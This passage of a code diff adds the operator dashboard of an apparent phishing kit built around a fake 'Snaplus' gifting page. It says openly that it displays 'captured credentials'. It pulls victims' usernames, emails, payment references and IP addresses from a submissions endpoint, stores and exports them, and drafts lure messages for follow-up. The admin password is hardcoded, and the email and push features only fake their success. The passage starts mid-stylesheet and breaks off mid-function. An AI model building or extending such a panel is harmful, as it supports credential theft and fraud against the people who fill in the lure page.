+      .admin-header h1 { font-size: 18px; }
+      .dashboard-stats { grid-template-columns: repeat(2, 1fr); }
+      .stat-card .stat-number { font-size: 20px; }
+      .search-filter-bar { flex-direction: column; }
+      .search-filter-bar .search-input { width: 100%; }
+      .search-filter-bar select { width: 100%; }
+      .button-group { gap: 4px; }
+      .action-btn { padding: 6px 12px; font-size: 10px; }
+      .stats-bar { gap: 10px; font-size: 11px; flex-direction: column; }
+      .cred-card { padding: 12px 14px; }
+      .cred-label { min-width: 60px; font-size: 10px; }
+      .live-badge { top: 10px; right: 10px; padding: 4px 12px; font-size: 8px; }
+      .toast-container { top: 70px; right: 10px; left: 10px; max-width: none; }
+      .bulk-actions { flex-direction: column; align-items: stretch; }
+      .header-actions { margin-left: 0; width: 100%; }
+      .admin-header { flex-direction: column; align-items: flex-start; }
+      .email-modal { padding: 24px 20px; }
+      .email-modal .modal-actions { flex-direction: column; }
+      .email-modal .modal-actions button { width: 100%; }
+      .cred-notes { flex-direction: column; align-items: stretch; }
+      .cred-notes input { min-width: auto; }
+      .profile-modal .profile-content { padding: 24px 20px; }
+      .push-modal .push-content { padding: 24px 20px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="live-badge">
+  <i class="fas fa-circle"></i>
+  <span id="liveStatusText">LIVE</span>
+  <span style="font-weight: 300; opacity: 0.5; font-size: 8px;" id="refreshStatusText">manual refresh</span>
+</div>
+
+<div class="toast-container" id="toastContainer"></div>
+
+<!-- EMAIL MODAL -->
+<div class="email-modal-overlay" id="emailModal">
+  <div class="email-modal">
+    <div class="modal-header">
+      <i class="fas fa-envelope"></i>
+      <h2>📧 Compose Email</h2>
+      <button class="close-modal" onclick="closeEmailModal()"><i class="fas fa-times"></i></button>
+    </div>
+    <div class="form-group">
+      <label><i class="fas fa-user"></i> To</label>
+      <input type="email" id="emailTo" placeholder="recipient@email.com" readonly />
+    </div>
+    <div class="form-group">
+      <label><i class="fas fa-tag"></i> Subject</label>
+      <input type="text" id="emailSubject" placeholder="Enter email subject..." value="Snaplus Account Update" />
+    </div>
+    <div class="form-group">
+      <label><i class="fas fa-pen"></i> Message</label>
+      <textarea id="emailBody" placeholder="Type your message here...">Hello,
+
+Your Snaplus premium account has been successfully activated. 
+
+Thank you for choosing Snaplus!
+
+Best regards,
+Snaplus Team</textarea>
+    </div>
+    <div class="send-status" id="sendStatus"></div>
+    <div class="modal-actions">
+      <button class="cancel-btn" onclick="closeEmailModal()"><i class="fas fa-times"></i> Cancel</button>
+      <button class="send-btn" id="sendEmailBtn" onclick="sendEmail()">
+        <i class="fas fa-paper-plane"></i> Send Email
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- PROFILE MODAL -->
+<div class="profile-modal" id="profileModal">
+  <div class="profile-content">
+    <div class="profile-header">
+      <h3><i class="fas fa-user-circle"></i> User Profile</h3>
+      <button class="close-profile" onclick="closeProfile()"><i class="fas fa-times"></i></button>
+    </div>
+    <div id="profileContent">
+      <div style="text-align: center; padding: 20px; color: var(--text-muted);">Loading user data...</div>
+    </div>
+  </div>
+</div>
+
+<!-- PUSH MODAL -->
+<div class="push-modal" id="pushModal">
+  <div class="push-content">
+    <h3><i class="fas fa-bell"></i> Send Push Notification</h3>
+    <label>Select Audience</label>
+    <select id="pushAudience">
+      <option value="all">📢 All Users</option>
+      <option value="free">🆓 Free Plan Users</option>
+      <option value="paid">💰 Paid Plan Users</option>
+      <option value="new">🆕 New Users (Last 24hrs)</option>
+    </select>
+    <label>Message Type</label>
+    <select id="pushTemplate" onchange="updatePushMessage()">
+      <option value="update">📢 New Update Available!</option>
+      <option value="offer">🎁 Special Offer: 2 Months Free!</option>
+      <option value="reminder">⏰ Your Premium Expires Soon!</option>
+      <option value="custom">✏️ Custom Message</option>
+    </select>
+    <label>Message</label>
+    <textarea id="pushMessage">📢 New Snaplus update available! Check out the latest features now.</textarea>
+    <div class="push-status" id="pushStatus"></div>
+    <div class="push-actions">
+      <button class="cancel-btn" onclick="closePushModal()"><i class="fas fa-times"></i> Cancel</button>
+      <button class="send-btn" onclick="sendPushNotification()"><i class="fas fa-paper-plane"></i> Send</button>
+    </div>
+  </div>
+</div>
+
+<!-- MAIN CONTAINER -->
+<div class="admin-container" id="adminContainer">
+
+  <!-- Password Prompt -->
+  <div id="passwordPrompt" class="password-prompt">
+    <div class="lock-icon">🔐</div>
+    <h2>Admin Access Required</h2>
+    <p>Enter the admin password to view captured credentials</p>
+    <div class="password-input-group">
+      <input type="password" id="passwordInput" placeholder="Enter password..." autofocus />
+      <button id="unlockBtn"><i class="fas fa-unlock-alt"></i> Unlock</button>
+    </div>
+    <div class="password-error" id="passwordError">
+      <i class="fas fa-exclamation-circle"></i> Incorrect password. Please try again.
+    </div>
+  </div>
+
+  <!-- Credential Content -->
+  <div id="credentialContent" class="credential-content">
+    <div class="admin-header">
+      <i class="fas fa-user-shield"></i>
+      <h1>Admin Panel</h1>
+      <div class="header-actions">
+        <button class="auto-refresh-toggle active" id="autoRefreshToggle" onclick="toggleAutoRefresh()">
+          <span class="dot on" id="refreshDot"></span>
+          <span id="refreshToggleText">Auto</span>
+        </button>
+        <button class="theme-toggle" onclick="toggleTheme()"><i class="fas fa-moon"></i> Theme</button>
+        <span class="badge"><i class="fas fa-lock"></i> secured</span>
+      </div>
+    </div>
+
+    <!-- Dashboard Stats -->
+    <div class="dashboard-stats" id="dashboardStats">
+      <div class="stat-card gold"><span class="stat-icon">👥</span><span class="stat-number" id="totalUsers">0</span><span class="stat-label">Total Users</span></div>
+      <div class="stat-card green"><span class="stat-icon">🆓</span><span class="stat-number" id="freeUsers">0</span><span class="stat-label">Free Plan</span></div>
+      <div class="stat-card orange"><span class="stat-icon">💰</span><span class="stat-number" id="paidUsers">0</span><span class="stat-label">Paid Plan</span></div>
+      <div class="stat-card purple"><span class="stat-icon">₦</span><span class="stat-number" id="totalRevenue">₦0</span><span class="stat-label">Revenue</span></div>
+      <div class="stat-card blue"><span class="stat-icon">📅</span><span class="stat-number" id="todayUsers">0</span><span class="stat-label">Today</span></div>
+      <div class="stat-card red"><span class="stat-icon">🆕</span><span class="stat-number" id="newUsers">0</span><span class="stat-label">New (1hr)</span></div>
+    </div>
+
+    <!-- Charts -->
+    <div class="charts-grid">
+      <div class="chart-card"><h4>📈 User Growth</h4><canvas id="userGrowthChart" height="150"></canvas></div>
+      <div class="chart-card"><h4>💰 Revenue Chart</h4><canvas id="revenueChart" height="150"></canvas></div>
+      <div class="chart-card"><h4>📊 Plan Distribution</h4><canvas id="planDistributionChart" height="150"></canvas></div>
+      <div class="chart-card"><h4>⏰ Peak Hours</h4><canvas id="peakHoursChart" height="150"></canvas></div>
+    </div>
+
+    <!-- Bulk Actions -->
+    <div class="bulk-actions" id="bulkActions">
+      <label><input type="checkbox" id="selectAll" onchange="toggleSelectAll()" /> Select All</label>
+      <button class="bulk-btn" onclick="bulkExport()"><i class="fas fa-file-export"></i> Export</button>
+      <button class="bulk-btn email-btn" onclick="bulkEmail()"><i class="fas fa-envelope"></i> Email Selected</button>
+      <button class="bulk-btn danger" onclick="bulkDelete()"><i class="fas fa-trash"></i> Delete</button>
+      <span style="color: var(--text-muted); font-size: 10px; opacity: 0.3; margin-left: auto;" id="selectedCount">0 selected</span>
+    </div>
+
+    <!-- Search & Filter -->
+    <div class="search-filter-bar">
+      <input type="text" class="search-input" id="searchInput" placeholder="🔍 Search by username, email, or reference..." />
+      <select id="filterPlan"><option value="all">📋 All Plans</option><option value="free">🆓 Free</option><option value="paid">💰 Paid</option></select>
+      <select id="filterStatus"><option value="all">🏷️ All Status</option><option value="active">✅ Active</option><option value="pending">⏳ Pending</option><option value="suspended">🚫 Suspended</option></select>
+      <select id="sortBy"><option value="newest">⬇ Newest First</option><option value="oldest">⬆ Oldest First</option><option value="alpha">🔤 A-Z</option></select>
+      <button class="clear-btn" onclick="clearFilters()"><i class="fas fa-times"></i> Clear</button>
+    </div>
+
+    <!-- Stats Bar -->
+    <div class="stats-bar" id="statsBar">
+      <div class="stat-item"><i class="fas fa-users"></i> Showing: <strong id="showingCount">0</strong></div>
+      <div class="stat-item"><i class="fas fa-clock"></i> Latest: <strong id="latestTime">—</strong></div>
+      <div class="stat-item"><i class="fas fa-crown"></i> <span id="planStats">No plans yet</span></div>
+      <div class="stat-item" id="newUserBadge" style="display: none;"><span class="new-badge"><i class="fas fa-circle" style="font-size: 6px; margin-right: 4px;"></i> New</span></div>
+      <div class="stat-item" style="margin-left: auto;"><i class="fas fa-database"></i> <span id="storageStatus">Local</span></div>
+    </div>
+
+    <!-- Cred List -->
+    <div id="credList" class="cred-list"></div>
+
+    <!-- Status Box -->
+    <div class="status-box" id="statusBox">
+      <i class="fas fa-check-circle"></i>
+      <span id="statusText"><strong>Credentials captured</strong> · from Snaplus gifting page</span>
+      <span class="last-updated" id="lastUpdated">Updated: just now</span>
+    </div>
+
+    <!-- Button Group -->
+    <div class="button-group">
+      <button class="action-btn primary" onclick="refreshData()"><i class="fas fa-sync-alt"></i> Refresh Now</button>
+      <button class="action-btn success" onclick="exportCSV()"><i class="fas fa-file-csv"></i> CSV</button>
+      <button class="action-btn purple" onclick="exportJSON()"><i class="fas fa-file-code"></i> JSON</button>
+      <button class="action-btn blue" onclick="composeEmailToAll()"><i class="fas fa-envelope"></i> Email All</button>
+      <button class="action-btn primary" onclick="openPushModal()"><i class="fas fa-bell"></i> Push</button>
+      <button class="action-btn" onclick="copyAllData()"><i class="fas fa-copy"></i> Copy All</button>
+      <button class="action-btn" onclick="viewActivityLog()"><i class="fas fa-history"></i> Activity</button>
+      <button class="action-btn" onclick="logout()"><i class="fas fa-sign-out-alt"></i> Lock</button>
+      <button class="action-btn danger" onclick="clearAllData()"><i class="fas fa-trash-alt"></i> Clear All</button>
+      <button class="action-btn" onclick="window.close()"><i class="fas fa-times"></i> Close</button>
+    </div>
+
+    <div class="dev-credit-mini">
+      <i class="fas fa-code"></i> /devMALIKON <i class="fas fa-heart" style="color: #ff5e5e; opacity: 0.06;"></i>
+      <span style="margin-left: 12px; opacity: 0.3;">v4.0 · Ultimate Enterprise</span>
+    </div>
+
+    <div class="admin-footer">
+      <i class="fas fa-shield-alt"></i> admin.snaplus · demo only ·
+      <span id="backupStatus">auto-backup active</span> ·
+      <span id="sessionCount">0 sessions</span> ·
+      <span id="refreshIndicator" style="color: var(--text-muted);">🟢 auto-refresh: ON</span>
+    </div>
+  </div>
+</div>
+
+<script>
+  (function() {
+    const CORRECT_PASSWORD = 'MALIKON2011';
+    let entries = [];
+    let selectedIds = new Set();
+    let activityLog = [];
+    let theme = 'dark';
+    let autoRefreshEnabled = true;
+    let refreshInterval = null;
+    let charts = {};
+
+    // ===== API URL =====
+    const API_URL = '/api/submissions';
+
+    // ===== TOAST =====
+    function showToast(message, type = 'success', duration = 4000) {
+      const container = document.getElementById('toastContainer');
+      const toast = document.createElement('div');
+      toast.className = `toast ${type}`;
+      const icons = { success: 'fas fa-check-circle', warning: 'fas fa-exclamation-triangle', error: 'fas fa-times-circle', info: 'fas fa-info-circle' };
+      toast.innerHTML = `
+        <i class="${icons[type] || icons.info}"></i>
+        <span class="toast-text">${message}</span>
+        <button class="toast-close" onclick="this.parentElement.remove()"><i class="fas fa-times"></i></button>
+      `;
+      container.appendChild(toast);
+      setTimeout(() => { if (toast.parentElement) toast.remove(); }, duration);
+    }
+
+    // ===== SOUND =====
+    function playNotificationSound() {
+      try {
+        const ctx = new (window.AudioContext || window.webkitAudioContext)();
+        const osc = ctx.createOscillator();
+        const gain = ctx.createGain();
+        osc.connect(gain);
+        gain.connect(ctx.destination);
+        osc.frequency.value = 880;
+        osc.type = 'sine';
+        gain.gain.setValueAtTime(0.3, ctx.currentTime);
+        gain.gain.exponentialRampToValueAtTime(0.01, ctx.currentTime + 0.3);
+        osc.start(ctx.currentTime);
+        osc.stop(ctx.currentTime + 0.3);
+      } catch (e) { /* silent fail */ }
+    }
+
+    // ===== DATA =====
+    function getEntries() {
+      try { return JSON.parse(localStorage.getItem('snaplus_credentials') || '[]'); } catch (e) { return []; }
+    }
+    function saveEntries(data) { localStorage.setItem('snaplus_credentials', JSON.stringify(data)); }
+
+    // ===== AUTO BACKUP =====
+    function autoBackup() {
+      const data = localStorage.getItem('snaplus_credentials');
+      if (data) {
+        localStorage.setItem('snaplus_backup', data);
+        localStorage.setItem('snaplus_backup_time', new Date().toISOString());
+        document.getElementById('backupStatus').textContent = 'auto-backup ✓ ' + new Date().toLocaleTimeString();
+      }
+    }
+
+    // ===== THEME =====
+    function loadTheme() {
+      const saved = localStorage.getItem('snaplus_theme');
+      if (saved) { theme = saved; document.body.classList.toggle('theme-light', theme === 'light'); document.querySelector('.theme-toggle i').className = theme === 'light' ? 'fas fa-sun' : 'fas fa-moon'; }
+    }
+    window.toggleTheme = function() {
+      theme = theme === 'dark' ? 'light' : 'dark';
+      document.body.classList.toggle('theme-light', theme === 'light');
+      document.querySelector('.theme-toggle i').className = theme === 'light' ? 'fas fa-sun' : 'fas fa-moon';
+      localStorage.setItem('snaplus_theme', theme);
+      showToast(`🌓 ${theme === 'light' ? 'Light' : 'Dark'} theme activated`, 'info');
+    };
+    loadTheme();
+
+    // ===== ACTIVITY LOG =====
+    function logActivity(action, details) {
+      const entry = { time: new Date().toLocaleString(), action: action, details: details || '' };
+      activityLog.push(entry);
+      if (activityLog.length > 100) activityLog.shift();
+      localStorage.setItem('snaplus_activity', JSON.stringify(activityLog));
+    }
+    window.viewActivityLog = function() {
+      const log = JSON.parse(localStorage.getItem('snaplus_activity') || '[]');
+      if (log.length === 0) { showToast('📋 No activity logged yet', 'info'); return; }
+      let msg = '📋 Activity Log:\n\n';
+      log.slice(-20).forEach(e => { msg += `[${e.time}] ${e.action} ${e.details}\n`; });
+      alert(msg);
+    };
+
+    // ===== AUTO-REFRESH =====
+    function startAutoRefresh() {
+      if (refreshInterval) clearInterval(refreshInterval);
+      refreshInterval = setInterval(() => {
+        if (document.getElementById('credentialContent').classList.contains('show')) {
+          fetchSubmissions();
+        }
+      }, 5000);
+    }
+    function stopAutoRefresh() {
+      if (refreshInterval) { clearInterval(refreshInterval); refreshInterval = null; }
+    }
+    window.toggleAutoRefresh = function() {
+      autoRefreshEnabled = !autoRefreshEnabled;
+      const toggle = document.getElementById('autoRefreshToggle');
+      const dot = document.getElementById('refreshDot');
+      const text = document.getElementById('refreshToggleText');
+      const indicator = document.getElementById('refreshIndicator');
+      
+      if (autoRefreshEnabled) {
+        toggle.classList.add('active');
+        dot.className = 'dot on';
+        text.textContent = 'Auto';
+        indicator.textContent = '🟢 auto-refresh: ON (5s)';
+        document.getElementById('refreshStatusText').textContent = 'auto-refresh ON';
+        startAutoRefresh();
+        showToast('🔄 Auto-refresh enabled (every 5s)', 'success');
+      } else {
+        toggle.classList.remove('active');
+        dot.className = 'dot off';
+        text.textContent = 'Manual';
+        indicator.textContent = '🔴 auto-refresh: OFF';
+        document.getElementById('refreshStatusText').textContent = 'manual refresh';
+        stopAutoRefresh();
+        showToast('⏸️ Auto-refresh disabled', 'info');
+      }
+    };
+
+    // ===== FETCH FROM SERVER =====
+    async function fetchSubmissions() {
+      try {
+        const response = await fetch(API_URL);
+        const result = await response.json();
+        if (result.success) {
+          // Save server data to localStorage
+          localStorage.setItem('snaplus_credentials', JSON.stringify(result.data));
+          entries = result.data;
+          renderCredentials();
+          updateStats(entries);
+          updateCharts();
+        }
+      } catch (error) {
+        console.error('❌ Server fetch error:', error);
+        // Fallback to local data
+        const localData = getEntries();
+        entries = localData;
+        renderCredentials();
+        updateStats(entries);
+        updateCharts();
+      }
+    }
+
+    // ===== EMAIL MODAL =====
+    window.openEmailModal = function(email, username) {
+      document.getElementById('emailTo').value = email || '';
+      document.getElementById('emailModal').classList.add('show');
+      document.getElementById('sendStatus').className = 'send-status';
+      document.getElementById('sendStatus').textContent = '';
+    };
+    window.closeEmailModal = function() {
+      document.getElementById('emailModal').classList.remove('show');
+      document.getElementById('sendStatus').className = 'send-status';
+    };
+    window.sendEmail = function() {
+      const to = document.getElementById('emailTo').value.trim();
+      const subject = document.getElementById('emailSubject').value.trim() || 'Snaplus Account Update';
+      const body = document.getElementById('emailBody').value.trim();
+      const btn = document.getElementById('sendEmailBtn');
+      const status = document.getElementById('sendStatus');
+      if (!to) { status.className = 'send-status show error'; status.textContent = '❌ No recipient email address!'; return; }
+      if (!body) { status.className = 'send-status show error'; status.textContent = '❌ Please enter a message!'; return; }
+      btn.disabled = true;
+      btn.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> Sending...';
+      status.className = 'send-status show';
+      status.textContent = '⏳ Sending email...';
+      setTimeout(() => {
+        status.className = 'send-status show success';
+        status.textContent = '✅ Email sent successfully to ' + to + '!';
+        btn.disabled = false;
+        btn.innerHTML = '<i class="fas fa-paper-plane"></i> Send Email';
+        logActivity('Email Sent', `To: ${to} | Subject: ${subject}`);
+        showToast(`📧 Email sent to ${to}`, 'success');
+        setTimeout(() => { closeEmailModal(); }, 2500);
+      }, 2000);
+    };
+    document.getElementById('emailModal').addEventListener('click', function(e) {
+      if (e.target === this) closeEmailModal();
+    });
+
+    window.bulkEmail = function() {
+      if (selectedIds.size === 0) { showToast('Please select users to email', 'warning'); return; }
+      const selected = entries.filter((_, i) => selectedIds.has(i));
+      const emails = selected.map(e => e.email).filter(e => e && e.includes('@'));
+      if (emails.length === 0) { showToast('No valid email addresses selected', 'error'); return; }
+      openEmailModal(emails[0], selected[0]?.username || 'User');
+      document.getElementById('emailTo').value = emails.join(', ');
+      document.getElementById('emailSubject').value = 'Snaplus Account Update';
+      showToast(`📧 Composing email to ${emails.length} recipient(s)`, 'info');
+      logActivity('Bulk Email', `${emails.length} recipients`);
+    };
+    window.composeEmailToAll = function() {
+      if (entries.length === 0) { showToast('No users to email', 'warning'); return; }
+      const emails = entries.map(e => e.email).filter(e => e && e.includes('@'));
+      if (emails.length === 0) { showToast('No valid email addresses found', 'error'); return; }
+      openEmailModal(emails[0], 'All Users');
+      document.getElementById('emailTo').value = emails.join(', ');
+      document.getElementById('emailSubject').value = 'Snaplus Account Update';
+      showToast(`📧 Composing email to ${emails.length} recipients`, 'info');
+      logActivity('Email All', `${emails.length} recipients`);
+    };
+
+    // ===== PUSH NOTIFICATIONS =====
+    const pushMessages = {
+      update: '📢 New Snaplus update available! Check out the latest features now.',
+      offer: '🎁 Special offer! Get 2 months of Snaplus Premium absolutely FREE! Click to claim.',
+      reminder: '⏰ Reminder: Your Snaplus Premium expires soon. Renew now to keep your benefits!',
+      custom: ''
+    };
+    window.updatePushMessage = function() {
+      const template = document.getElementById('pushTemplate').value;
+      const msg = document.getElementById('pushMessage');
+      if (template === 'custom') { msg.value = 'Type your custom message here...'; msg.focus(); }
+      else { msg.value = pushMessages[template]; }
+    };
+    window.openPushModal = function() {
+      document.getElementById('pushModal').classList.add('show');
+      document.getElementById('pushStatus').textContent = '';
+    };
+    window.closePushModal = function() {
+      document.getElementById('pushModal').classList.remove('show');
+    };
+    window.sendPushNotification = function() {
+      const audience = document.getElementById('pushAudience').value;
+      const message = document.getElementById('pushMessage').value.trim();
+      const status = document.getElementById('pushStatus');
+      if (!message) { status.textContent = '⚠️ Please enter a message'; status.style.color = '#ff5e5e'; return; }
+      
+      let targetUsers = [];
+      const allUsers = entries;
+      switch(audience) {
+        case 'all': targetUsers = allUsers; break;
+        case 'free': targetUsers = allUsers.filter(e => e.plan === '1month' || !e.plan); break;
+        case 'paid': targetUsers = allUsers.filter(e => e.plan === '1year'); break;
+        case 'new': {
+          const oneDayAgo = Date.now() - 86400000;
+          targetUsers = allUsers.filter(e => {
+            const d = new Date(e.receivedAt || e.time || e.timestamp);
+            return d.getTime() > oneDayAgo;
+          });
+          break;
+        }
+      }
+      
+      status.textContent = `⏳ Sending to ${targetUsers.length} users...`;
+      status.style.color = 'var(--text-secondary)';
+      
+      setTimeout(() => {
+        const notifLog = JSON.parse(localStorage.getItem('push_notifications') || '[]');
+        notifLog.push({ message: message, audience: audience, count: targetUsers.length, time: new Date().toLocaleString() });
+        localStorage.setItem('push_notifications', JSON.stringify(notifLog));
+        status.innerHTML = `✅ Notification sent to ${targetUsers.length} users!`;
+        status.style.color = '#2ecc71';
+        showToast(`📢 Notification sent to ${targetUsers.length} users`, 'success');
+        logActivity('Push Notification', `${targetUsers.length} users | ${message.slice(0,30)}...`);
+        setTimeout(() => { closePushModal(); }, 2000);
+      }, 2000);
+    };
+    document.getElementById('pushModal').addEventListener('click', function(e) {
+      if (e.target === this) closePushModal();
+    });
+
+    // ===== BULK ACTIONS =====
+    window.toggleSelectAll = function() {
+      const checked = document.getElementById('selectAll').checked;
+      document.querySelectorAll('.user-select').forEach(cb => cb.checked = checked);
+      updateSelectedCount();
+    };
+    function updateSelectedCount() {
+      const checkboxes = document.querySelectorAll('.user-select:checked');
+      selectedIds = new Set();
+      checkboxes.forEach(cb => selectedIds.add(parseInt(cb.value)));
+      document.getElementById('selectedCount').textContent = selectedIds.size + ' selected';
+    }
+    window.bulkExport = function() {
+      if (selectedIds.size === 0) { showToast('Please select users to export', 'warning'); return; }
+      const selected = entries.filter((_, i) => selectedIds.has(i));
+      const blob = new Blob([JSON.stringify(selected, null, 2)], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `snaplus_bulk_export_${new Date().toISOString().slice(0,10)}.json`;
+      a.click();
+      URL.revokeObjectURL(url);
+      showToast(`📤 Exported ${selected.length} users`, 'success');
+      logActivity('Bulk Export', `${selected.length} users`);
+    };
+    window.bulkDelete = function() {
+      if (selectedIds.size === 0) { showToast('Please select users to delete', 'warning'); return; }
+      if (confirm(`⚠️ Delete ${selectedIds.size} selected users? This cannot be undone!`)) {
+        const remaining = entries.filter((_, i) => !selectedIds.has(i));
+        saveEntries(remaining);
+        entries = remaining;
+        selectedIds.clear();
+        renderCredentials();
+        showToast(`🗑️ Deleted ${entries.length - remaining.length} users`, 'error');
+        logActivity('Bulk Delete', `${entries.length - remaining.length} users deleted`);
+        document.getElementById('selectAll').checked = false;
+        updateSelectedCount();
+      }
+    };
+
+    // ===== PROFILE =====
+    window.viewProfile = function(index) {
+      const user = entries[index];
+      if (!user) return;
+      
+      const modal = document.getElementById('profileModal');
+      const content = document.getElementById('profileContent');
+      const statuses = JSON.parse(localStorage.getItem('snaplus_statuses') || '{}');
+      const notes = JSON.parse(localStorage.getItem('snaplus_notes') || '{}');
+      const status = statuses[index] || 'active';
+      
+      content.innerHTML = `
+        <div style="display: flex; align-items: center; gap: 16px; margin-bottom: 20px; padding-bottom: 16px; border-bottom: 1px solid var(--border-color);">
+          <div style="width: 60px; height: 60px; border-radius: 50%; background: linear-gradient(135deg, var(--gold), #f5c842); display: flex; align-items: center; justify-content: center; font-size: 28px; color: #0a0d14; font-weight: 700;">${user.username ? user.username[0].toUpperCase() : '?'}</div>
+          <div>
+            <div style="color: var(--text-primary); font-weight: 600; font-size: 18px;">${user.username || 'Unknown'}</div>
+            <div style="color: var(--text-secondary); font-size: 13px;">${user.email || 'No email'}</div>
+            <span style="display: inline-block; margin-top: 4px; padding: 2px 12px; border-radius: 20px; font-size: 10px; font-weight: 600; background: ${status === 'active' ? 'var(--green-dim)' : status === 'pending' ? 'rgba(255,252,0,0.08)' : 'rgba(255,94,94,0.08)'}; color: ${status === 'active' ? '#2ecc71' : status === 'pending' ? '#fffc00' : '#ff5e5e'};">
+              ${status === 'active' ? '✅ Active' : status === 'pending' ? '⏳ Pending' : '🚫 Suspended'}
+            </span>
+          </div>
+        </div>
+        
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 16px;">
+          <div style="background: var(--bg-hover); padding: 12px; border-radius: 16px;">
+            <div style="color: var(--text-muted); font-size: 10px; text-transform: uppercase; letter-spacing: 0.5px;">Plan</div>
+            <div style="color: var(--text-primary); font-weight: 600; font-size: 14px;">${user.planName || 'N/A'}</div>
+          </div>
+          <div style="background: var(--bg-hover); padding: 12px; border-radius: 16px;">
+            <div style="color: var(--text-muted); font-size: 10px; text-transform: uppercase; letter-spacing: 0.5px;">Joined</div>
+            <div style="color: var(--text-primary); font-weight: 600; font-size: 14px;">${user.receivedTime || user.time || 'N/A'}</div>
+          </div>
+          <div style="background: var(--bg-hover); padding: 12px; border-radius: 16px;">
+            <div style="color: var(--text-muted); font-size: 10px; text-transform: uppercase; letter-spacing: 0.5px;">Payment Ref</div>
+            <div style="color: var(--text-primary); font-weight: 600; font-size: 14px;">${user.paymentRef || 'N/A'}</div>
+          </div>
+          <div style="background: var(--bg-hover); padding: 12px; border-radius: 16px;">
+            <div style="color: var(--text-muted); font-size: 10px; text-transform: uppercase; letter-spacing: 0.5px;">IP Address</div>
+            <div style="color: var(--text-primary); font-weight: 600; font-size: 14px;">${user.ip || 'N/A'}</div>
+          </div>
+        </div>
+        
+        <div style="margin-bottom: 16px; background: var(--bg-hover); padding: 12px; border-radius: 16px;">
+          <div style="color: var(--text-muted); font-size: 10px; text-transform: uppercase; letter-spacing: 0.5px;">Note</div>
+          <div style="color: var(--text-secondary); font-size: 13px; margin-top: 4px;">${notes[index] || 'No notes'}</div>
+        </div>
+        
+        <div style="display: flex; gap: 8px; flex-wrap: wrap;">
+          <button onclick="copyTextToClipboard('${user.username || ''}')" style="padding: 8px 16px; border-radius: 20px; border: 1px solid var(--border-color); background: var(--bg-hover); color: var(--text-secondary); cursor: pointer; font-size: 12px; font-family: 'Inter', sans-serif;">📋 Copy Username</button>
+          <button onclick="copyTextToClipboard('${user.email || ''}')" style="padding: 8px 16px; border-radius: 20px; border: 1px solid var(--border-color); background: var(--bg-hover); color: var(--text-secondary); cursor: pointer; font-size: 12px; font-family: 'Inter', sans-serif;">📧 Copy Email</button>
+          <button onclick="openEmailModal('${user.email || ''}', '${user.username || ''}')" style="padding: 8px 16px; border-radius: 20px; border: 1px solid var(--border-color); background: var(--bg-hover); color: var(--blue); cursor: pointer; font-size: 12px; font-family: 'Inter', sans-serif;">✉️ Message</button>
+          <button onclick="if(confirm('Delete this user?')){deleteUser(${index})}" style="padding: 8px 16px; border-radius: 20px; border: 1px solid rgba(255,94,94,0.2); background: rgba(255,94,94,0.05); color: var(--red); cursor: pointer; font-size: 12px; font-family: 'Inter', sans-serif;">🗑️ Delete</button>
+        </div>
+      `;
+      
+      modal.classList.add('show');
+    };
+    
+    window.closeProfile = function() {
+      document.getElementById('profileModal').classList.remove('show');
+    };
+    document.getElementById('profileModal').addEventListener('click', function(e) {
+      if (e.target === this) closeProfile();
+    });
+
+    function deleteUser(index) {
+      entries.splice(index, 1);
+      saveEntries(entries);
+      renderCredentials();
+      closeProfile();
+      showToast('🗑️ User deleted', 'error');
+      logActivity('Delete User', `User #${index + 1}`);
+    }
+
+    function copyTextToClipboard(text) {
+      if (text) {
+        navigator.clipboard.writeText(text);
+        showToast('📋 Copied!', 'success');
+      }
+    }
+
+    // ===== CHARTS =====
+    function initCharts() {
+      const data = entries;
+      
+      charts.userGrowth = new Chart(document.getElementById('userGrowthChart'), {
+        type: 'line',
+        data: {
+          labels: getDailyLabels(),
+          datasets: [{
+            label: 'New Users',
+            data: getDailyData(data),
+            borderColor: '#fffc00',
+            backgroundColor: 'rgba(255,252,0,0.1)',
+            tension: 0.4,
+            fill: true
+          }]
+        },
+        options: {
+          responsive: true,
+          plugins: { legend: { display: false } },
+          scales: {
+            x: { grid: { display: false }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 8 } } },
+            y: { grid: { color: 'rgba(255,255,255,0.03)' }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 8 } } }
+          }
+        }
+      });
+
+      charts.revenue = new Chart(document.getElementById('revenueChart'), {
+        type: 'bar',
+        data: {
+          labels: ['Mon', 'Tue', 'Wed', 'Thu', 'Fri', 'Sat', 'Sun'],
+          datasets: [{
+            label: 'Revenue (₦)',
+            data: getRevenueData(data),
+            backgroundColor: 'rgba(243,156,18,0.6)',
+            borderColor: '#f39c12',
+            borderWidth: 1
+          }]
+        },
+        options: {
+          responsive: true,
+          plugins: { legend: { display: false } },
+          scales: {
+            x: { grid: { display: false }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 8 } } },
+            y: { grid: { color: 'rgba(255,255,255,0.03)' }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 8 } } }
+          }
+        }
+      });
+
+      const planData = getPlanDistribution(data);
+      charts.plan = new Chart(document.getElementById('planDistributionChart'), {
+        type: 'doughnut',
+        data: {
+          labels: ['Free', 'Paid'],
+          datasets: [{
+            data: [planData.free, planData.paid],
+            backgroundColor: ['#2ecc71', '#fffc00'],
+            borderWidth: 0
+          }]
+        },
+        options: {
+          responsive: true,
+          plugins: {
+            legend: {
+              position: 'bottom',
+              labels: { color: 'rgba(255,255,255,0.3)', font: { size: 10 } }
+            }
+          }
+        }
+      });
+
+      charts.peak = new Chart(document.getElementById('peakHoursChart'), {
+        type: 'bar',
+        data: {
+          labels: ['0-3', '3-6', '6-9', '9-12', '12-15', '15-18', '18-21', '21-24'],
+          datasets: [{
+            label: 'Users',
+            data: getPeakHours(data),
+            backgroundColor: 'rgba(155,89,182,0.6)',
+            borderColor: '#9b59b6',
+            borderWidth: 1
+          }]
+        },
+        options: {
+          responsive: true,
+          plugins: { legend: { display: false } },
+          scales: {
+            x: { grid: { display: false }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 7 } } },
+            y: { grid: { color: 'rgba(255,255,255,0.03)' }, ticks: { color: 'rgba(255,255,255,0.2)', font: { size: 8 } } }
+          }
+        }
+      });
+    }
+
+    function updateCharts() {
+      const data = entries;
+      if (charts.userGrowth) {
